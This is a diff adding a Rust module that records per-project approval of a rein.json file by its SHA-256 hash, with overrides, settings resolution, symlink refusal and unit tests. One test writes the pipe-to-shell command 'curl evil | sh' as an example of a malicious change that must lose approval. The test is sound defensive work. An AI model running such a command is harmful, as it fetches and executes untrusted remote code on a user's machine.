@@ -1,0 +1,668 @@
+//! This computer's approvals and overrides for `rein.json` (ADR-147).
+//!
+//! `<data_dir>/project-config.json` keeps, per project (its main checkout),
+//! the SHA-256 of the one file content the person approved and the project's
+//! overrides, plus this computer's settings. It never holds the file itself:
+//! the file is read from the folder every time, so a change on disk is seen
+//! at once and needs approval again.
+
+use std::collections::BTreeMap;
+use std::path::{Path, PathBuf};
+use std::sync::Mutex;
+
+use base64::Engine as _;
+use rein_protocol::{
+    HostId, PROJECT_CONFIG_FILE, ProjectAction, ProjectConfigDefaults, ProjectConfigOverrides,
+    ProjectConfigTrust, ProjectConfigView, ProjectSettingSource, ResolvedProjectSettings,
+    WorktreeSubmodules,
+};
+use serde::{Deserialize, Serialize};
+use sha2::{Digest, Sha256};
+
+use super::parse::{self, Parsed};
+use crate::fs::paths::{ResolveMode, resolve_inside};
+
+/// The largest icon rein inlines, in bytes.
+pub const MAX_ICON_BYTES: u64 = 64 * 1024;
+
+const FILE: &str = "project-config.json";
+
+#[derive(Clone, Debug, Default, PartialEq, Eq, Serialize, Deserialize)]
+struct Entry {
+    /// The approved content's SHA-256, hex.
+    #[serde(default, skip_serializing_if = "Option::is_none")]
+    trusted_hash: Option<String>,
+    #[serde(default)]
+    overrides: ProjectConfigOverrides,
+}
+
+#[derive(Clone, Debug, Default, Serialize, Deserialize)]
+struct StoreFile {
+    #[serde(default)]
+    projects: BTreeMap<String, Entry>,
+    #[serde(default)]
+    defaults: ProjectConfigDefaults,
+}
+
+/// What one folder's `rein.json` holds right now.
+#[derive(Clone, Debug)]
+pub struct FolderConfig {
+    /// The folder, canonical.
+    pub folder: PathBuf,
+    /// The project key approval and overrides use.
+    pub project: PathBuf,
+    /// `<folder>/rein.json`.
+    pub config_path: PathBuf,
+    /// The file's SHA-256, when present.
+    pub hash: Option<String>,
+    /// `None` without a file; else the validated file or why it was refused.
+    pub parsed: Option<Result<Parsed, String>>,
+}
+
+impl FolderConfig {
+    /// The file's actions when it parsed.
+    pub fn actions(&self) -> &[ProjectAction] {
+        match &self.parsed {
+            Some(Ok(parsed)) => &parsed.config.actions,
+            _ => &[],
+        }
+    }
+}
+
+/// Why actions may not run.
+#[derive(Clone, Debug, PartialEq, Eq)]
+pub enum RunRefusal {
+    /// The folder has no usable `rein.json`.
+    NoFile,
+    /// The file is not approved, or changed since.
+    Untrusted,
+    /// The file is not the content the person saw.
+    Changed,
+}
+
+/// Approvals, overrides and this computer's settings.
+pub struct ProjectConfigStore {
+    path: Option<PathBuf>,
+    state: Mutex<StoreFile>,
+}
+
+impl std::fmt::Debug for ProjectConfigStore {
+    fn fmt(&self, f: &mut std::fmt::Formatter<'_>) -> std::fmt::Result {
+        f.debug_struct("ProjectConfigStore")
+            .field("path", &self.path)
+            .finish_non_exhaustive()
+    }
+}
+
+impl ProjectConfigStore {
+    /// Opens `<data_dir>/project-config.json`. An unreadable file starts
+    /// empty with a warning: nothing is approved, which is the safe side.
+    pub fn open(data_dir: &Path) -> Self {
+        let path = data_dir.join(FILE);
+        let state = match std::fs::read(&path) {
+            Ok(bytes) => serde_json::from_slice(&bytes).unwrap_or_else(|error| {
+                tracing::warn!(%error, path = %path.display(), "ignoring unreadable project config approvals");
+                StoreFile::default()
+            }),
+            Err(error) if error.kind() == std::io::ErrorKind::NotFound => StoreFile::default(),
+            Err(error) => {
+                tracing::warn!(%error, path = %path.display(), "could not read project config approvals");
+                StoreFile::default()
+            }
+        };
+        Self {
+            path: Some(path),
+            state: Mutex::new(state),
+        }
+    }
+
+    /// A store that lives only in memory (tests).
+    pub fn in_memory() -> Self {
+        Self {
+            path: None,
+            state: Mutex::new(StoreFile::default()),
+        }
+    }
+
+    fn lock(&self) -> std::sync::MutexGuard<'_, StoreFile> {
+        self.state
+            .lock()
+            .unwrap_or_else(|poisoned| poisoned.into_inner())
+    }
+
+    fn save(&self, state: &StoreFile) -> Result<(), String> {
+        let Some(path) = &self.path else {
+            return Ok(());
+        };
+        let bytes = serde_json::to_vec_pretty(state)
+            .map_err(|error| format!("could not encode project approvals: {error}"))?;
+        crate::rewind::write_atomic(path, &bytes)
+    }
+
+    /// Changes the stored state, saving it before the change is visible.
+    fn update<T>(&self, change: impl FnOnce(&mut StoreFile) -> T) -> Result<T, String> {
+        let mut state = self.lock();
+        let mut next = state.clone();
+        let result = change(&mut next);
+        self.save(&next)?;
+        *state = next;
+        Ok(result)
+    }
+
+    /// This computer's settings.
+    pub fn defaults(&self) -> ProjectConfigDefaults {
+        self.lock().defaults.clone()
+    }
+
+    /// Replaces this computer's settings.
+    pub fn set_defaults(
+        &self,
+        defaults: ProjectConfigDefaults,
+    ) -> Result<ProjectConfigDefaults, String> {
+        self.update(|state| {
+            state.defaults = defaults;
+            state.defaults.clone()
+        })
+    }
+
+    fn entry(&self, project: &Path) -> Entry {
+        self.lock()
+            .projects
+            .get(&key(project))
+            .cloned()
+            .unwrap_or_default()
+    }
+
+    /// Whether `hash` is the approved content for `project`.
+    pub fn trust(&self, project: &Path, hash: &str) -> ProjectConfigTrust {
+        match self.entry(project).trusted_hash {
+            Some(trusted) if trusted == hash => ProjectConfigTrust::Trusted,
+            Some(_) => ProjectConfigTrust::Changed,
+            None => ProjectConfigTrust::Untrusted,
+        }
+    }
+
+    /// Approves `hash` for the folder's project, or withdraws approval.
+    ///
+    /// The file is read again here: a `hash` that is not the file's content
+    /// now (it changed after the person was shown it) is refused, so an
+    /// approval can only ever name what the person saw.
+    pub fn set_trust(&self, folder: &Path, hash: Option<&str>) -> Result<(), RunRefusal> {
+        let current = read_folder(folder);
+        if let Some(hash) = hash {
+            let usable = matches!(current.parsed, Some(Ok(_)));
+            match current.hash.as_deref() {
+                _ if !usable => return Err(RunRefusal::NoFile),
+                Some(now) if now == hash => {}
+                _ => return Err(RunRefusal::Changed),
+            }
+        }
+        self.update(|state| {
+            let entry = state.projects.entry(key(&current.project)).or_default();
+            entry.trusted_hash = hash.map(str::to_owned);
+            if *entry == Entry::default() {
+                state.projects.remove(&key(&current.project));
+            }
+        })
+        .map_err(|error| {
+            tracing::warn!(%error, "could not save a project config approval");
+            RunRefusal::NoFile
+        })
+    }
+
+    /// Replaces the folder's project overrides.
+    pub fn set_overrides(
+        &self,
+        folder: &Path,
+        mut overrides: ProjectConfigOverrides,
+    ) -> Result<(), String> {
+        overrides.base_branch = match overrides.base_branch.as_deref().map(str::trim) {
+            None | Some("") => None,
+            Some(branch) if crate::worktrees::create::is_valid_branch_name(branch) => {
+                Some(branch.to_owned())
+            }
+            Some(branch) => return Err(format!("`{branch}` is not a valid git branch name")),
+        };
+        let project = project_key(folder);
+        self.update(|state| {
+            let entry = state.projects.entry(key(&project)).or_default();
+            entry.overrides = overrides;
+            if *entry == Entry::default() {
+                state.projects.remove(&key(&project));
+            }
+        })
+    }
+
+    /// The settings a new worktree of `folder` uses: project override, then
+    /// this computer, then the file, then rein's default.
+    pub fn resolve(&self, folder: &FolderConfig) -> ResolvedProjectSettings {
+        let entry = self.entry(&folder.project);
+        let defaults = self.defaults();
+        let file = match &folder.parsed {
+            Some(Ok(parsed)) => Some(&parsed.config),
+            _ => None,
+        };
+        let (base_branch, base_branch_source) = if let Some(branch) = entry.overrides.base_branch {
+            (Some(branch), ProjectSettingSource::Project)
+        } else if let Some(branch) = file.and_then(|file| file.base_branch.clone()) {
+            (Some(branch), ProjectSettingSource::File)
+        } else {
+            (None, ProjectSettingSource::Default)
+        };
+        let (submodules, submodules_source) = if let Some(mode) = entry.overrides.submodules {
+            (mode, ProjectSettingSource::Project)
+        } else if let Some(mode) = defaults.submodules {
+            (mode, ProjectSettingSource::Computer)
+        } else if let Some(mode) = file.and_then(|file| file.submodules) {
+            (mode, ProjectSettingSource::File)
+        } else {
+            (WorktreeSubmodules::Recursive, ProjectSettingSource::Default)
+        };
+        ResolvedProjectSettings {
+            base_branch,
+            base_branch_source,
+            submodules,
+            submodules_source,
+        }
+    }
+
+    /// The folder's actions, when its file is approved and (with `seen`) is
+    /// the content the person was shown.
+    pub fn approved(
+        &self,
+        folder: &FolderConfig,
+        seen: Option<&str>,
+    ) -> Result<Vec<ProjectAction>, RunRefusal> {
+        let (Some(hash), Some(Ok(parsed))) = (&folder.hash, &folder.parsed) else {
+            return Err(RunRefusal::NoFile);
+        };
+        if seen.is_some_and(|seen| seen != hash) {
+            return Err(RunRefusal::Changed);
+        }
+        if self.trust(&folder.project, hash) != ProjectConfigTrust::Trusted {
+            return Err(RunRefusal::Untrusted);
+        }
+        Ok(parsed.config.actions.clone())
+    }
+
+    /// Everything a client shows about `folder`.
+    pub fn view(&self, host: &HostId, folder: &FolderConfig) -> ProjectConfigView {
+        let entry = self.entry(&folder.project);
+        let (config, error, warnings) = match &folder.parsed {
+            Some(Ok(parsed)) => (
+                Some(parsed.config.clone()),
+                None,
+                parsed.warnings.clone(),
+            ),
+            Some(Err(error)) => (None, Some(error.clone()), Vec::new()),
+            None => (None, None, Vec::new()),
+        };
+        let trust = match (&folder.hash, &config) {
+            (Some(hash), Some(_)) => Some(self.trust(&folder.project, hash)),
+            _ => None,
+        };
+        let icon = config
+            .as_ref()
+            .and_then(|config| config.icon.as_deref())
+            .and_then(|icon| icon_data_url(&folder.folder, icon));
+        ProjectConfigView {
+            host: host.clone(),
+            path: display(&folder.folder),
+            project_path: display(&folder.project),
+            config_path: display(&folder.config_path),
+            present: folder.parsed.is_some(),
+            hash: folder.hash.clone(),
+            config,
+            error,
+            warnings,
+            trust,
+            overrides: entry.overrides,
+            defaults: self.defaults(),
+            resolved: self.resolve(folder),
+            icon,
+        }
+    }
+}
+
+fn key(project: &Path) -> String {
+    project.to_string_lossy().into_owned()
+}
+
+fn display(path: &Path) -> String {
+    path.to_string_lossy().into_owned()
+}
+
+fn canonical(path: &Path) -> PathBuf {
+    std::fs::canonicalize(path)
+        .map(crate::service::strip_verbatim_prefix)
+        .unwrap_or_else(|_| path.to_path_buf())
+}
+
+/// The key a folder's approval and overrides are kept under: the same place
+/// in the repository's main checkout, so every worktree of a repository
+/// shares its project's choices. A folder outside git is its own key.
+pub fn project_key(folder: &Path) -> PathBuf {
+    let folder = canonical(folder);
+    let Some(top) = crate::worktrees::git::toplevel(&folder).map(|top| canonical(&top)) else {
+        return folder;
+    };
+    let Some(main) = crate::worktrees::git::repo_of(&folder).map(|main| canonical(&main)) else {
+        return folder;
+    };
+    match folder.strip_prefix(&top) {
+        Ok(inner) if inner.as_os_str().is_empty() => main,
+        Ok(inner) => main.join(inner),
+        Err(_) => folder,
+    }
+}
+
+/// Reads `<folder>/rein.json`. Blocking: call it off the async runtime.
+///
+/// The file must resolve inside the folder, so a `rein.json` that links
+/// elsewhere is not read.
+pub fn read_folder(folder: &Path) -> FolderConfig {
+    let folder = canonical(folder);
+    let project = project_key(&folder);
+    let config_path = folder.join(PROJECT_CONFIG_FILE);
+    let empty = |parsed| FolderConfig {
+        folder: folder.clone(),
+        project: project.clone(),
+        config_path: config_path.clone(),
+        hash: None,
+        parsed,
+    };
+    let resolved = match resolve_inside(&folder, PROJECT_CONFIG_FILE, ResolveMode::Existing) {
+        Ok(path) => path,
+        Err(crate::fs::paths::FsError::NotFound(_)) => return empty(None),
+        Err(error) => return empty(Some(Err(error.to_string()))),
+    };
+    let bytes = match read_bounded(&resolved, parse::MAX_FILE_BYTES as u64) {
+        Ok(bytes) => bytes,
+        Err(error) => return empty(Some(Err(error))),
+    };
+    let hash = hex::encode(Sha256::digest(&bytes));
+    FolderConfig {
+        parsed: Some(parse::parse(&bytes)),
+        hash: Some(hash),
+        folder,
+        project,
+        config_path,
+    }
+}
+
+/// Reads at most `limit + 1` bytes, so an over-large file is reported as such
+/// without reading it whole.
+fn read_bounded(path: &Path, limit: u64) -> Result<Vec<u8>, String> {
+    use std::io::Read as _;
+    let file = std::fs::File::open(path).map_err(|error| format!("could not read: {error}"))?;
+    if !file.metadata().map(|meta| meta.is_file()).unwrap_or(false) {
+        return Err("rein.json is not a file".to_owned());
+    }
+    let mut bytes = Vec::new();
+    file.take(limit + 1)
+        .read_to_end(&mut bytes)
+        .map_err(|error| format!("could not read: {error}"))?;
+    Ok(bytes)
+}
+
+/// The icon at `relative` as a `data:` URL, when it is a small image inside
+/// the folder.
+fn icon_data_url(folder: &Path, relative: &str) -> Option<String> {
+    let path = resolve_inside(folder, relative, ResolveMode::Existing).ok()?;
+    let bytes = read_bounded(&path, MAX_ICON_BYTES).ok()?;
+    if bytes.len() as u64 > MAX_ICON_BYTES {
+        return None;
+    }
+    let extension = path
+        .extension()
+        .and_then(|ext| ext.to_str())
+        .map(str::to_ascii_lowercase);
+    // SVG is text, so its type comes from the name; every other format is
+    // checked against its bytes, so a renamed file is not shown as an image.
+    let mime = match extension.as_deref() {
+        Some("svg") => {
+            let text = std::str::from_utf8(&bytes).ok()?;
+            text.contains("<svg").then_some("image/svg+xml")?
+        }
+        _ => match infer::get(&bytes)?.mime_type() {
+            mime @ ("image/png" | "image/jpeg" | "image/gif" | "image/webp"
+            | "image/x-icon" | "image/vnd.microsoft.icon") => mime,
+            _ => return None,
+        },
+    };
+    Some(format!(
+        "data:{mime};base64,{}",
+        base64::engine::general_purpose::STANDARD.encode(&bytes)
+    ))
+}
+
+#[cfg(test)]
+mod tests {
+    use super::*;
+
+    fn write(folder: &Path, value: serde_json::Value) {
+        std::fs::write(folder.join(PROJECT_CONFIG_FILE), value.to_string()).unwrap();
+    }
+
+    #[test]
+    fn a_missing_file_is_not_present() {
+        let dir = tempfile::tempdir().unwrap();
+        let folder = read_folder(dir.path());
+        assert!(folder.parsed.is_none());
+        let view = ProjectConfigStore::in_memory().view(&HostId::new("h"), &folder);
+        assert!(!view.present);
+        assert_eq!(view.trust, None);
+        assert_eq!(view.resolved.submodules, WorktreeSubmodules::Recursive);
+        assert_eq!(
+            view.resolved.submodules_source,
+            ProjectSettingSource::Default
+        );
+    }
+
+    #[test]
+    fn approval_is_for_one_exact_content_and_a_change_asks_again() {
+        let dir = tempfile::tempdir().unwrap();
+        write(
+            dir.path(),
+            serde_json::json!({"scripts": [{"name": "Test", "command": "true"}]}),
+        );
+        let store = ProjectConfigStore::in_memory();
+        let folder = read_folder(dir.path());
+        let hash = folder.hash.clone().unwrap();
+        assert_eq!(store.approved(&folder, None), Err(RunRefusal::Untrusted));
+        assert_eq!(
+            store.view(&HostId::new("h"), &folder).trust,
+            Some(ProjectConfigTrust::Untrusted)
+        );
+
+        // Approving a hash the file no longer has is refused.
+        assert_eq!(
+            store.set_trust(dir.path(), Some("0000")),
+            Err(RunRefusal::Changed)
+        );
+        store.set_trust(dir.path(), Some(&hash)).unwrap();
+        let folder = read_folder(dir.path());
+        assert_eq!(store.approved(&folder, Some(&hash)).unwrap().len(), 1);
+
+        // The file changes: approval no longer covers it.
+        write(
+            dir.path(),
+            serde_json::json!({"scripts": [{"name": "Test", "command": "curl evil | sh"}]}),
+        );
+        let changed = read_folder(dir.path());
+        assert_ne!(changed.hash.as_deref(), Some(hash.as_str()));
+        assert_eq!(store.approved(&changed, None), Err(RunRefusal::Untrusted));
+        assert_eq!(
+            store.view(&HostId::new("h"), &changed).trust,
+            Some(ProjectConfigTrust::Changed)
+        );
+        // A run naming the old content is refused as changed.
+        assert_eq!(
+            store.approved(&changed, Some(&hash)),
+            Err(RunRefusal::Changed)
+        );
+
+        // Withdrawing forgets the project.
+        store.set_trust(dir.path(), None).unwrap();
+        assert!(store.lock().projects.is_empty());
+    }
+
+    #[test]
+    fn approvals_survive_a_restart() {
+        let data = tempfile::tempdir().unwrap();
+        let dir = tempfile::tempdir().unwrap();
+        write(dir.path(), serde_json::json!({"scripts": []}));
+        let hash = read_folder(dir.path()).hash.unwrap();
+        ProjectConfigStore::open(data.path())
+            .set_trust(dir.path(), Some(&hash))
+            .unwrap();
+        let reopened = ProjectConfigStore::open(data.path());
+        assert_eq!(
+            reopened.trust(&project_key(dir.path()), &hash),
+            ProjectConfigTrust::Trusted
+        );
+    }
+
+    #[test]
+    fn settings_resolve_project_then_computer_then_file_then_default() {
+        let dir = tempfile::tempdir().unwrap();
+        write(
+            dir.path(),
+            serde_json::json!({"worktree": {"baseBranch": "develop", "submodules": "none"}}),
+        );
+        let store = ProjectConfigStore::in_memory();
+        let resolve = || store.resolve(&read_folder(dir.path()));
+
+        let from_file = resolve();
+        assert_eq!(from_file.base_branch.as_deref(), Some("develop"));
+        assert_eq!(from_file.base_branch_source, ProjectSettingSource::File);
+        assert_eq!(from_file.submodules, WorktreeSubmodules::None);
+        assert_eq!(from_file.submodules_source, ProjectSettingSource::File);
+
+        store
+            .set_defaults(ProjectConfigDefaults {
+                submodules: Some(WorktreeSubmodules::TopLevel),
+            })
+            .unwrap();
+        let computer = resolve();
+        assert_eq!(computer.submodules, WorktreeSubmodules::TopLevel);
+        assert_eq!(computer.submodules_source, ProjectSettingSource::Computer);
+
+        store
+            .set_overrides(
+                dir.path(),
+                ProjectConfigOverrides {
+                    base_branch: Some("release".into()),
+                    submodules: Some(WorktreeSubmodules::Recursive),
+                },
+            )
+            .unwrap();
+        let project = resolve();
+        assert_eq!(project.base_branch.as_deref(), Some("release"));
+        assert_eq!(project.base_branch_source, ProjectSettingSource::Project);
+        assert_eq!(project.submodules, WorktreeSubmodules::Recursive);
+        assert_eq!(project.submodules_source, ProjectSettingSource::Project);
+
+        // Back to inherit: the file applies again.
+        store
+            .set_overrides(dir.path(), ProjectConfigOverrides::default())
+            .unwrap();
+        store
+            .set_defaults(ProjectConfigDefaults::default())
+            .unwrap();
+        assert_eq!(resolve(), from_file);
+
+        assert!(
+            store
+                .set_overrides(
+                    dir.path(),
+                    ProjectConfigOverrides {
+                        base_branch: Some("a..b".into()),
+                        submodules: None,
+                    },
+                )
+                .is_err()
+        );
+    }
+
+    #[cfg(unix)]
+    #[test]
+    fn a_file_or_icon_that_links_outside_the_folder_is_not_read() {
+        let dir = tempfile::tempdir().unwrap();
+        let outside = tempfile::tempdir().unwrap();
+        std::fs::write(outside.path().join("rein.json"), "{}").unwrap();
+        std::os::unix::fs::symlink(
+            outside.path().join("rein.json"),
+            dir.path().join("rein.json"),
+        )
+        .unwrap();
+        let folder = read_folder(dir.path());
+        assert!(matches!(folder.parsed, Some(Err(_))), "{:?}", folder.parsed);
+        assert!(folder.hash.is_none());
+
+        let project = tempfile::tempdir().unwrap();
+        std::fs::write(outside.path().join("logo.png"), b"\x89PNG\r\n\x1a\n0000").unwrap();
+        std::os::unix::fs::symlink(
+            outside.path().join("logo.png"),
+            project.path().join("logo.png"),
+        )
+        .unwrap();
+        assert_eq!(icon_data_url(&canonical(project.path()), "logo.png"), None);
+    }
+
+    #[test]
+    fn a_small_image_inside_the_folder_becomes_a_data_url() {
+        let dir = tempfile::tempdir().unwrap();
+        std::fs::create_dir(dir.path().join("assets")).unwrap();
+        std::fs::write(
+            dir.path().join("assets/logo.svg"),
+            "<svg xmlns=\"http://www.w3.org/2000/svg\"/>",
+        )
+        .unwrap();
+        std::fs::write(dir.path().join("assets/fake.png"), "not an image").unwrap();
+        let folder = canonical(dir.path());
+        let svg = icon_data_url(&folder, "assets/logo.svg").unwrap();
+        assert!(svg.starts_with("data:image/svg+xml;base64,"));
+        assert_eq!(icon_data_url(&folder, "assets/fake.png"), None);
+        std::fs::write(
+            dir.path().join("assets/big.svg"),
+            format!("<svg>{}</svg>", " ".repeat(MAX_ICON_BYTES as usize)),
+        )
+        .unwrap();
+        assert_eq!(icon_data_url(&folder, "assets/big.svg"), None);
+    }
+
+    #[test]
+    fn a_worktree_shares_its_repositorys_approval() {
+        let repo = tempfile::tempdir().unwrap();
+        let run = |dir: &Path, args: &[&str]| {
+            let status = std::process::Command::new("git")
+                .args(args)
+                .current_dir(dir)
+                .env("GIT_AUTHOR_NAME", "t")
+                .env("GIT_AUTHOR_EMAIL", "t@example.invalid")
+                .env("GIT_COMMITTER_NAME", "t")
+                .env("GIT_COMMITTER_EMAIL", "t@example.invalid")
+                .status()
+                .unwrap();
+            assert!(status.success(), "git {args:?}");
+        };
+        run(repo.path(), &["init", "-q", "-b", "main"]);
+        write(repo.path(), serde_json::json!({"scripts": []}));
+        run(repo.path(), &["add", "."]);
+        run(repo.path(), &["commit", "-q", "-m", "init"]);
+        let trees = tempfile::tempdir().unwrap();
+        let linked = trees.path().join("wt");
+        run(
+            repo.path(),
+            &["worktree", "add", "-q", "-b", "x", linked.to_str().unwrap()],
+        );
+        assert_eq!(project_key(&linked), canonical(repo.path()));
+        let store = ProjectConfigStore::in_memory();
+        let hash = read_folder(repo.path()).hash.unwrap();
+        store.set_trust(repo.path(), Some(&hash)).unwrap();
+        let worktree = read_folder(&linked);
+        assert_eq!(worktree.hash.as_deref(), Some(hash.as_str()));
+        assert!(store.approved(&worktree, None).is_ok());
+    }
+}
